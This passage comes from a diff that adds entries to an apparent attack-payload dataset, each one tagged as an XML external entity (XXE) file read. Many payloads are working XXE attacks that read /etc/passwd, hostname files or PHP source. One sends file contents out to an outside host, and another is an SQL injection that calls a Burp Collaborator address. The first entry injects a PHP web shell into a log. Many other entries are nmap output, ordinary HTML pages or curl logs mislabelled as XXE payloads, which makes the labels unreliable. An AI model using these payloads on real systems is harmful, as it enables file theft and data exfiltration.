+    "payload": "root@kali:~# nc 10.10.148.44 80\n    GET /<?php system($_GET['cmd']); ?>\n    HTTP/1.1 400 Bad Request\n    Date: Sun, 03 May 2020 02:20:10 GMT\n    Server: Apache/2.4.38 (Debian)\n    Content-Length: 302\n    Connection: close\n    Content-Type: text/html; charset=iso-8859-1\n\n    <!DOCTYPE HTML PUBLIC \"-//IETF//DTD HTML 2.0//EN\">\n    <html><head>\n    <title>400 Bad Request</title>\n    </head><body>\n    <h1>Bad Request</h1>\n    <p>Your browser sent a request that this server could not understand.<br />\n    </p>\n    <hr>\n    <address>Apache/2.4.38 (Debian) Server at 172.17.0.2 Port 80</address>\n    </body></html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /api/user?xml HTTP/1.1\n  Host: 10.10.138.24\n  Upgrade-Insecure-Requests: 1\n  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/99.0.4844.74 Safari/537.36\n  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9\n  Accept-Encoding: gzip, deflate\n  Accept-Language: en-GB,en-US;q=0.9,en;q=0.8\n  Connection: close\n  Content-Type: application/xml; charset=utf-8\n  Content-Length: 190\n\n  <?xml version=\"1.0\"?>\n  <!DOCTYPE foo [ <!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/var/www/html/controllers/Website.php\"> ]>\n    <data>\n      <id>\n    &xxe;\n      </id>\n    </data>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "PORT     STATE SERVICE         VERSION\n22/tcp   open  ssh             OpenSSH 8.2p1 Ubuntu 4ubuntu0.11 (Ubuntu Linux; protocol 2.0)\n| ssh-hostkey:\n|   3072 55:41:5a:65:e3:d8:c2:4f:59:a1:68:b6:79:8a:e3:fb (RSA)\n|   256 79:8a:12:64:cc:5c:d2:b7:38:dd:4f:07:76:4f:92:e2 (ECDSA)\n|_  256 ce:e2:28:01:5f:0f:6a:77:df:1e:0a:79:df:9a:54:47 (ED25519)\n8080/tcp open  http            Apache Tomcat 8.5.93\n|_http-title: Apache Tomcat/8.5.93\n|_http-favicon: Apache Tomcat\n8888/tcp open  sun-answerbook?\n| fingerprint-strings:\n|   GetRequest, HTTPOptions:\n|     HTTP/1.1 200 OK\n|     Content-Type: text/html\n|     Date: Sun, 09 Nov 2025 14:11:57 GMT\n|     Connection: close\n|     <!doctype html>\n|     <html>\n|     <!-- {{{ head -->\n|     <head>\n|     <link rel=\"icon\" href=\"../favicon.ico\" />\n|     <meta charset=\"utf-8\">\n|     <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge,chrome=1\">\n|_    <svg aria-hidden=\"true\" style=\"position: absolute; width: 0; height: 0; overflow: hidden;\" version=\"1.1\" xm",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE data [\n<!ENTITY file SYSTEM \"file:///etc/passwd\"> ]>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!--?xml version=\"1.0\" ?-->\n<!DOCTYPE replace [<!ENTITY ent SYSTEM \"file:///flag\"> ]>\n<order>\n  <table_num>1</table_num>\n <food>&ent;</food>\n</order>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE IATA_AIDX_FlightLegNotifRQ [\n  <!ENTITY xxe SYSTEM \"file:///etc/hostname\">\n]>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE foo [ <!ELEMENT foo ANY > <!ENTITY xxe SYSTEM \"file:///etc/passwd\" >]><root><email>&xxe;</email><password></password></root>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE svg [\n<!ENTITY output SYSTEM \"file:///etc/passwd\">\n]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" version=\"1.1\">\n<xxe>&output;</xxe>\n<rect width=\"300\" height=\"100\"\nstyle=\"fill:rgb(0,0,255);stroke-width:1;stroke:rgb(0,0,0)\" />\n</svg>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<%3fxml+version%3d\"1.0\"%3f><!DOCTYPE+root+[<!ENTITY+test+SYSTEM+'file%3a///etc/passwd'>]><root><user>%26test%3b</user></root>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE html>\n<html>\n<head>\n    <meta charset=\"utf-8\" />\n    <title>blacklist</title>\n</head>\n<body>\n    <p>sqli, sqli, sqli~~~ we have blacklist. see <a href=\"/source\">source</a>.</p>\n    <h2>38.86.162.36:</h3>\n    <ul>\n        <li>[2014-12-17 06:34:42] \"65\" <a href=\"/search?ip=38.86.162.36&id=42980\">search</a></li>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Nmap scan report for 10.10.11.194\nHost is up (0.11s latency).\nNot shown: 65532 closed tcp ports (reset)\nPORT     STATE SERVICE         VERSION\n22/tcp   open  ssh             OpenSSH 8.2p1 Ubuntu 4ubuntu0.5 (Ubuntu Linux; protocol 2.0)\n| ssh-hostkey:\n|   3072 ad0d84a3fdcc98a478fef94915dae16d (RSA)\n|   256 dfd6a39f68269dfc7c6a0c29e961f00c (ECDSA)\n|_  256 5797565def793c2fcbdb35fff17c615c (ED25519)\n80/tcp   open  http            nginx 1.18.0 (Ubuntu)\n|_http-title: Did not follow redirect to http://soccer.htb/\n| http-methods:\n|_  Supported Methods: GET HEAD POST OPTIONS\n|_http-server-header: nginx/1.18.0 (Ubuntu)\n9091/tcp open  xmltec-xmlmail?\n| fingerprint-strings:\n|   DNSStatusRequestTCP, DNSVersionBindReqTCP, Help, RPCCheck, SSLSessionReq, drda, informix:\n|     HTTP/1.1 400 Bad Request\n|     Connection: close\n|   GetRequest:\n|     HTTP/1.1 404 Not Found\n|     Content-Security-Policy: default-src 'none'\n|     X-Content-Type-Options: nosniff\n|     Content-Type: text/html; charset=utf-8\n|     Content-Length: 139\n|     Date: Mon, 19 Dec 2022 13:32:35 GMT\n|     Connection: close\n|     <!DOCTYPE html>\n|     <html lang=\"en\">\n|     <head>\n|     <meta charset=\"utf-8\">\n|     <title>Error</title>\n|     </head>\n|     <body>\n|     <pre>Cannot GET /</pre>\n|     </body>\n|     </html>\n|   HTTPOptions, RTSPRequest:\n|     HTTP/1.1 404 Not Found\n|     Content-Security-Policy: default-src 'none'\n|     X-Content-Type-Options: nosniff",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Nmap scan report for 10.10.11.170\nHost is up (0.089s latency).\nNot shown: 65533 closed ports\nPORT     STATE SERVICE    VERSION\n22/tcp   open  ssh        OpenSSH 8.2p1 Ubuntu 4ubuntu0.5 (Ubuntu Linux; protocol 2.0)\n8080/tcp open  http-proxy\n| fingerprint-strings:\n|   GetRequest:\n|     HTTP/1.1 200\n|     Content-Type: text/html;charset=UTF-8\n|     Content-Language: en-US\n|     Date: Sat, 09 Jul 2022 19:01:58 GMT\n|     Connection: close\n|     <!DOCTYPE html>\nsnip..\n|_    Request</h1></body></html>\n| http-methods:\n|_  Supported Methods: GET HEAD OPTIONS\n|_http-title: Red Panda Search | Made with Spring Boot",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE arz  [Entity] >",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!ENTITY % file SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">\n<!ENTITY % init \"<!ENTITY &#37; trick SYSTEM 'http://10.10.14.13:2222/?p=%file;'>\" >",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "PORT     STATE SERVICE VERSION\n80/tcp   open  http    Apache httpd 2.4.52\n3000/tcp open  ppp?\n| fingerprint-strings:\n|   GetRequest:\n|     HTTP/1.1 200 OK\n|     X-XSS-Protection: 1\n|     X-Instance-ID: i3D7nWb4BARMskXKt\n|     Content-Type: text/html; charset=utf-8\n|     Vary: Accept-Encoding\n|     Date: Sat, 09 Apr 2022 19:09:17 GMT\n|     Connection: close\n|     <!DOCTYPE html>\n|     <html>\n|     <head>\n|     <link rel=\"stylesheet\" type=\"text/css\" class=\"__meteor-css__\" href=\"/3ab95015403368c507c78b4228d38a494ef33a08.css?meteor_css_resource=tr\nue\">\n|     <meta charset=\"utf-8\" />\n|     <meta http-equiv=\"content-type\" content=\"text/html; charset=utf-8\" />\n|     <meta http-equiv=\"expires\" content=\"-1\" />\n|     <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\" />\n|     <meta name=\"fragment\" content=\"!\" />\n|     <meta name=\"distribution\" content=\"global\" />\n|     <meta name=\"rating\" content=\"general\" />\n|     <meta name=\"viewport\" content=\"width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no\" />\n|     <meta name=\"mobile-web-app-capable\" content=\"yes\" />\n|     <meta name=\"apple-mobile-web-app-capable\" conten\n|   HTTPOptions:\n|     HTTP/1.1 200 OK\n|     X-XSS-Protection: 1\n8080/tcp open  http    Tornado httpd 5.0\n|_http-title: jamovi\n8081/tcp open  http    Tornado httpd 5.0\n|_http-title: 404: Not Found\n8082/tcp open  http    Tornado httpd 5.0\n|_http-title: 404: Not Found",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE html>\n<html>\n<head>\n    <title>File Upload Page</title>\n</head>\n<body>\n    <h1>Welcome to my PNG processing app</h1>\n\n\n    <form method=\"POST\" enctype=\"multipart/form-data\">\n        <input type=\"file\" name=\"file\" accept=\".png\">\n        <input type=\"submit\" value=\"Upload File\">\n    </form>\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <title>Cookie Monster's Secret Recipe</title>\n    <style>\n        body { font-family: Arial, sans-serif; text-align: center; margin-top: 50px; }\n        form { display: inline-block; padding: 20px; border: 1px solid #ccc; border-radius: 5px; }\n    </style>\n</head>\n<body>\n    <h1>Cookie Monster's Secret Recipe</h1>\n    <form action=\"login.php\" method=\"post\">\n        <input type=\"text\" name=\"username\" placeholder=\"Username\" required><br><br>\n        <input type=\"password\" name=\"password\" placeholder=\"Password\" required><br><br>\n        <input type=\"submit\" value=\"Login\">\n    </form>\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!doctype html>\n<html>\n<head>\n    <title>Login</title>\n    <link rel=\"stylesheet\" type=\"text/css\" href=\"//maxcdn.bootstrapcdn.com/bootstrap/3.3.5/css/bootstrap.min.css\">\n</head>\n<body>\n<div class=\"container\">\n    <div class=\"row\">\n        <div class=\"col-md-12\">\n            <div class=\"panel panel-primary\" style=\"margin-top:50px\">\n                <div class=\"panel-heading\">\n                    <h3 class=\"panel-title\">Log In</h3>\n                </div>\n                <div class=\"panel-body\">\n                    <form action=\"login.php\" method=\"POST\">\n                        <fieldset>\n                            <div class=\"form-group\">\n                                <label for=\"username\">Username:</label>\n                                <input type=\"text\" id=\"username\" name=\"username\" class=\"form-control\">\n                            </div>\n                            <div class=\"form-group\">\n                                <label for=\"password\">Password:</label>\n                                <div class=\"controls\">\n                                    <input type=\"password\" id=\"password\" name=\"password\" class=\"form-control\">\n                                </div>\n                            </div>\n                            <input type=\"hidden\" name=\"debug\" value=\"0\">\n\n                            <div class=\"form-actions\">\n                                <input type=\"submit\" value=\"Login\" class=\"btn btn-primary\">\n                            </div>\n                        </fieldset>\n                    </form>\n                </div>\n            </div>\n        </div>\n    </div>\n</div>\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"UTF-8\">\n  <meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n  <link rel=\"stylesheet\" href=\"style.css\">\n  <link rel=\"shortcut icon\" href=\"img/favicon.png\" type=\"image/x-icon\">\n  <!-- font (google) -->\n  <link href=\"https://fonts.googleapis.com/css2?family=Lato:ital,wght@0,400;0,700;1,400&display=swap\" rel=\"stylesheet\">\n  <title>Home</title>\n</head>\n<body>\n<header>\n  <nav>\n    <div class=\"logo-container\">\n      <a href=\"index.html\"><img src=\"img/binding_dark.gif\" alt=\"logo\"></a>\n    </div>\n    <div class=\"navigation-container\">\n      <ul>\n        <li><a href=\"index.html\">Home</a></li>\n        <li><a href=\"about.html\">About</a></li>\n        <li><a href=\"contact.html\">Contact</a></li>\n      </ul>\n    </div>\n  </nav>\n</header>\n  <section class=\"banner\">\n    <h1>Ha!!!!!! You looking for a flag?</h1>\n    <p>Keep Navigating</p>\n\n  </section><!-- .banner -->\n  <section class=\"sec-intro\">\n    <div class=\"col\">\n      <p>Haaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa</p>\n      <p>Keepppppppppppppp Searchinggggggggggggggggggg</p>\n      <img src=\"./img/multipage-html-img1.jpg\" alt=\"person\">\n      <figcaption>Don't give up!</figcaption>\n    </div>\n  </section><!-- .sec-intro -->\n\n  <footer>\n    <div class=\"bottombar\">Copyright © 2023 Your_Name. All rights reserved.</div>\n  </footer>\n\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n  <!DOCTYPE data [<!ENTITY pico SYSTEM '/etc/passwd'>]>\n  <data>\n    <ID>\n      &pico;\n    </ID>\n  </data>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!doctype html>\n                <h1 style=\"font-size:100px;\" align=\"center\">total 12\ndrwxr-xr-x 2 root root   32 Apr 12 10:09 __pycache__\n-rwxr-xr-x 1 root root 1241 Mar  6 03:27 app.py\n-rw-r--r-- 1 root root   58 Mar  6 19:44 flag\n-rwxr-xr-x 1 root root  268 Mar  6 03:27 requirements.txt\n</h1>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "./exploit.py\n\n[..snip..]\n[+] Trying Port 9000\n[+] Trying Port 9001\n[+] Trying Port 9002\n[+] Trying Port 9003\n[+] Trying Port 9004\n[+] Trying Port 9005\n[+] Trying Port 9006\n<!DOCTYPE html>\n<html>\n<head>\n        <title>Request</title>\n</head>\n<link rel=\"stylesheet\" type=\"text/css\" href=\"hacker.css\">\n<body>\n        <form action=\"/request\" method=\"POST\">\n                <input type=\"text\" name=\"url\">\n                <input type=\"submit\" name=\"sub\" value=\"sub\">\n        </form>\n        {&#39;Date&#39;: &#39;Wed, 09 Jun 2021 09:41:02 GMT&#39;, &#39;Server&#39;: &#39;Apache/2.4.41 (Ubuntu)&#39;, &#39;FLag&#39;: &#39;zh3r0{SSRF_0r_wh4t3v3r_ch4ll3ng3}&#39;, &#39;Content-Length&#39;: &#39;0&#39;, &#39;Keep-Alive&#39;: &#39;timeout=5, max=100&#39;, &#39;Connection&#39;: &#39;Keep-Alive&#39;, &#39;Content-Type&#39;: &#39;text/html; charset=UTF-8&#39;}\n<br>\n\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "[..snip..]\n[+] Guessing  7621\n<!doctype html>\n<html lang=\"en\">\n<head>\n<meta charset=\"UTF-8\">\n<title>Hackershala OTP BYPASS : User Profile</title>\n\n<link rel=\"stylesheet\" href=\"css/bootstrap.min.css\">\n</head>\n<body>\n<div class=\"container\">\n<div class=\"row jumbotron\">\n<div class=\"col-md-12\">\n<h2>\n<center>Simple OTP Bypass Simulation</center>\n</h2>\n<p>\n<center>Get Trained at hackershala.com</center>\n</p>\n</div>\n</div>\n<div class=\"row\">\n<div class=\"col-md-5 col-md-offset-3 well\">\n<h2>User Profile</h2>\n<h4>Welcome Hacker</h4>\n<p>Account Details: ctf{youdidit}</p>\n<p>Name: Admin </p>\n<p>Username admin </p>\n<p>Email <a href=\"/cdn-cgi/l/email-protection\" class=\"__cf_email__\" data-cfemail=\"1d7c797074735d7c79707473337e7270\">[email&#160;protected]</a></p>\n<br>\nClick here to <a href=\"logout.php\">Logout</a>\n</div>\n</div>\n</div>\n<script data-cfasync=\"false\" src=\"/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js\"></script></body>\n</html>",
+    "encoding": "json",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE note [\n    <!ELEMENT note (to,from,heading,body)>\n    <!ELEMENT to (#PCDATA)>\n    <!ELEMENT from (#PCDATA)>\n    <!ELEMENT heading (#PCDATA)>\n    <!ELEMENT body (#PCDATA)> ]>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [ <!ELEMENT foo ANY >\n<!ENTITY xxe SYSTEM \"file:///etc/passwd\" >]>\n<comment>\n  <name>&xxe;</name>\n  <author>DS</author>\n  <com>Hi</com>\n</comment>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<stockCheck>\n  <productId>&xxe;</productId>\n  <storeId>1</storeId>\n</stockCheck>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE data [\n  <!ENTITY ext SYSTEM \"file:///etc/passwd\">\n]>\n<info>&ext;</info>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!ENTITY test SYSTEM \"file:///etc/passwd\">",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE html>\n<html>\n<head>\n    <title>Announcements</title>\n</head>\n<body>\n    <link rel=\"stylesheet\" type=\"text/css\" href=\"/static/css/main.css\">\n    <link rel=\"stylesheet\" type=\"text/css\" href=\"/static/css/announcements.css\">\n    <header>\n            <nav>\n                <h1 class=\"\"><a href=\"/\">Portal home</a></h1>\n                <h1 class=\"align-right margin-right\"><a href=\"/announcements\">Announcements</a></h1>\n                <h1 class=\"align-right\"><a href=\"/upload\">Upload image</a></h1>\n            </nav>\n    </header>\n    <br><br><br>\n    <ul>\n        <li>An internal ftp server has been setup with credentials as user:heightofsecurity123!</li>\n        <li>The /upload endpoint now supports ftp, ftps, http and https protocols for uploading from url.</li>\n        <li>The /upload endpoint has been configured for easy scripting of uploads, and for uploading an image, one can simply pass a url with ?u=&lt;url&gt;.</li>\n    </ul>\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "$ curl http://127.0.0.1:3001/~r.michaels/\n  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current\n                                 Dload  Upload   Total   Spent    Left  Speed\n100   211  100   211    0     0  70333      0 --:--:-- --:--:-- --:--:-- 70333\n<html><head><title>401 Unauthorized</title></head>\n<body><h1>401 Unauthorized</h1>\n~r.michaels//: <pre>No authorization</pre>\n<hr><address><a href=\"//127.0.0.1:3001/\">127.0.0.1:3001</a></address>\n</body></html>\n\n$ curl http://127.0.0.1:3001/~r.michaels/ -u webapi_user:iamthebest\n  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current\n                                 Dload  Upload   Total   Spent    Left  Speed\n100   601    0   601    0     0   146k      0 --:--:-- --:--:-- --:--:--  146k\n<!DOCTYPE html>\n<html><head><meta charset=\"utf-8\"/>\n<style type=\"text/css\">\ntable {\n        border-top: 1px solid black;\n        border-bottom: 1px solid black;\n}\nth { background: aquamarine; }\ntr:nth-child(even) { background: lavender; }\n</style>\n<title>Index of ~r.michaels/</title></head>\n<body><h1>Index of ~r.michaels/</h1>\n<table cols=3>\n<thead>\n<tr><th>Name<th>Last modified<th align=right>Size\n<tbody>\n<tr><td><a href=\"../\">Parent Directory</a><td>16-Sep-2020 18:20<td align=right>1kB\n<tr><td><a href=\"id_rsa\">id_rsa</a><td>16-Sep-2020 16:52<td align=right>3kB\n</table>\n</body></html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "nadav@passage:~$ cat /etc/dbus-1/system.d/com.ubuntu.USBCreator.conf\n<!DOCTYPE busconfig PUBLIC\n \"-//freedesktop//DTD D-BUS Bus Configuration 1.0//EN\"\n \"http://www.freedesktop.org/standards/dbus/1.0/busconfig.dtd\">\n<busconfig>\n\n  <!-- Only root can own the service -->\n  <policy user=\"root\">\n    <allow own=\"com.ubuntu.USBCreator\"/>\n  </policy>\n\n  <!-- Allow anyone to invoke methods (further constrained by\n       PolicyKit privileges -->\n  <policy context=\"default\">\n    <allow send_destination=\"com.ubuntu.USBCreator\"\n           send_interface=\"com.ubuntu.USBCreator\"/>\n    <allow send_destination=\"com.ubuntu.USBCreator\"\n           send_interface=\"org.freedesktop.DBus.Introspectable\"/>\n    <allow send_destination=\"com.ubuntu.USBCreator\"\n           send_interface=\"org.freedesktop.DBus.Properties\"/>\n  </policy>\n\n</busconfig>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!DOCTYPE html>\n<html>\n<head>\n<meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n<style>\nbody, html {\n  height: 100%;\n  margin: 0;\n}\n\n.bg {\n  /* The image used */\n  background-image: url(\"brooklyn99.jpg\");\n\n  /* Full height */\n  height: 100%;\n\n  /* Center and scale the image nicely */\n  background-position: center;\n  background-repeat: no-repeat;\n  background-size: cover;\n}\n</style>\n</head>\n<body>\n\n<div class=\"bg\"></div>\n\n<p>This example creates a full page background image. Try to resize the browser window to see how it always will cover the full screen (when scrolled to top), and that it scales nicely on all screen sizes.</p>\n<!-- Have you ever heard of steganography? -->\n</body>\n</html>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\" standalone=\"yes\"?>\n<!DOCTYPE xxx [ <!ENTITY xxe SYSTEM \"file:///etc/hostname\" > ]>\n<svg width=\"150px\" height=\"50px\" xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\" version=\"1.1\">\n  <text font-size=\"16\" x=\"0\" y=\"16\">&xxe;</text>\n</svg>",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT trackingId FROM someTable WHERE trackingId = '<COOKIE-VALUE>'||(SELECT extractvalue(xmltype('<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM \"http://h9r49h8t93o98v0z0canusskqbw1kq.burpcollaborator.net/\"> %remote;]>'),'/l') FROM dual)||'",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "XML external entity read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<!ENTITY % file SYSTEM \"file:///etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; err SYSTEM 'file:///foo/%file;'>\">\n%eval;\n%err;",
+    "encoding": "none",
+    "expected_signal": "file content read through external entity",
+    "verify": "inject DOCTYPE with local file entity; look for file content in response"
   }
 ]
